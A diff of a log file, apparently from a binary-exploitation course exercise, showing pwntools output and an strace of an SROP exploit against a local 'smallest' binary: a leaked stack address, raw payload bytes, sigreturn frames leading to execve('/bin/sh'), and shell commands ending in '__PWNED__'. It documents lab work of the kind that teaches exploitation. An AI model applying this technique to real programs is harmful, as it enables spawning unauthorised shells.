@@ -1,20 +1,36 @@
---- exploit output (tail) ---
+--- exploit output ---
+[x] Starting local process '/home/ghx/ex2A_repo/src/03_advanced_rop/srop_smallest/smallest'
+[+] Starting local process '/home/ghx/ex2A_repo/src/03_advanced_rop/srop_smallest/smallest': pid 806
+[+] 泄露栈地址 stack_addr = 0x7ffe8a475e78
+[*] Process '/home/ghx/ex2A_repo/src/03_advanced_rop/srop_smallest/smallest' stopped with exit code 0 (pid 806)
 uid=1000(ghx) gid=1000(ghx) groups=1000(ghx),4(adm),24(cdrom),27(sudo),30(dip),46(plugdev),100(users),1001(docker)
 ghx
 /home/ghx/ex2A_repo/src/03_advanced_rop/srop_smallest
 __PWNED__
 [+] 成功拿到 shell，命令回显如上
-[*] Process '/home/ghx/ex2A_repo/src/03_advanced_rop/srop_smallest/smallest' stopped with exit code 0 (pid 4182)
---- 关键系统调用：/tmp/srop.trace ---
-4182  read(0,  <unfinished ...>
-4182  read(0,  <unfinished ...>
-4182  rt_sigreturn({mask=[]})           = 59
-4182  execve("/bin/sh", NULL, NULL)     = 0
-4182  read(0,  <unfinished ...>
-4183  execve("/usr/bin/id", ["id"], 0x616b26bfd3c8 /* 1 var */ <unfinished ...>
-4183  <... execve resumed>)             = 0
-4182  rt_sigreturn({mask=[]})           = 4183
-4184  execve("/usr/bin/whoami", ["whoami"], 0x616b26bfd3c8 /* 1 var */ <unfinished ...>
-4184  <... execve resumed>)             = 0
-4182  rt_sigreturn({mask=[]} <unfinished ...>
-4182  <... rt_sigreturn resumed>)       = 4184
+--- strace -f -e trace=read,rt_sigreturn,execve (smallest + /bin/sh) ---
+806   execve("/home/ghx/ex2A_repo/src/03_advanced_rop/srop_smallest/smallest", ["/home/ghx/ex2A_repo/src/03_advan"...], 0x78dd7bca08a0 /* 28 vars */ <unfinished ...>
+806   <... execve resumed>)             = 0
+806   read(0,  <unfinished ...>
+806   <... read resumed>"\260\0@\0\0\0\0\0\260\0@\0\0\0\0\0\260\0@\0\0\0\0\0", 1024) = 24
+806   read(0,  <unfinished ...>
+806   <... read resumed>"\263", 1024)   = 1
+806   read(0,  <unfinished ...>
+806   <... read resumed>"\260\0@\0\0\0\0\0aaaaaaaa\0\0\0\0\0\0\0\0\0\0\0\0\0\0\0\0"..., 1024) = 320
+806   read(0,  <unfinished ...>
+806   <... read resumed>"\276\0@\0\0\0\0\0bbbbbbb", 1024) = 15
+806   rt_sigreturn({mask=[]})           = 0
+806   read(0,  <unfinished ...>
+806   <... read resumed>"\260\0@\0\0\0\0\0cccccccc\0\0\0\0\0\0\0\0\0\0\0\0\0\0\0\0"..., 1024) = 328
+806   read(0,  <unfinished ...>
+806   <... read resumed>"\276\0@\0\0\0\0\0ccccccc", 1024) = 15
+806   rt_sigreturn({mask=[]})           = 59
+806   execve("/bin/sh", NULL, NULL)     = 0
+806   read(3, "\177ELF\2\1\1\3\0\0\0\0\0\0\0\0\3\0>\0\1\0\0\0\220\243\2\0\0\0\0\0"..., 832) = 832
+806   read(0,  <unfinished ...>
+806   <... read resumed>"id; whoami; pwd; echo __PWNED__;"..., 8192) = 38
+809   execve("/usr/bin/id", ["id"], 0x5e9df0db53c8 /* 1 var */) = 0
+806   --- SIGCHLD {si_signo=SIGCHLD, si_code=CLD_EXITED, si_pid=809, si_uid=1000, si_status=0, si_utime=0, si_stime=0} ---
+806   rt_sigreturn({mask=[]})           = 809
+806   --- SIGCHLD {si_signo=SIGCHLD, si_code=CLD_EXITED, si_pid=810, si_uid=1000, si_status=0, si_utime=0, si_stime=0} ---
+806   rt_sigreturn({mask=[]} <unfinished ...>
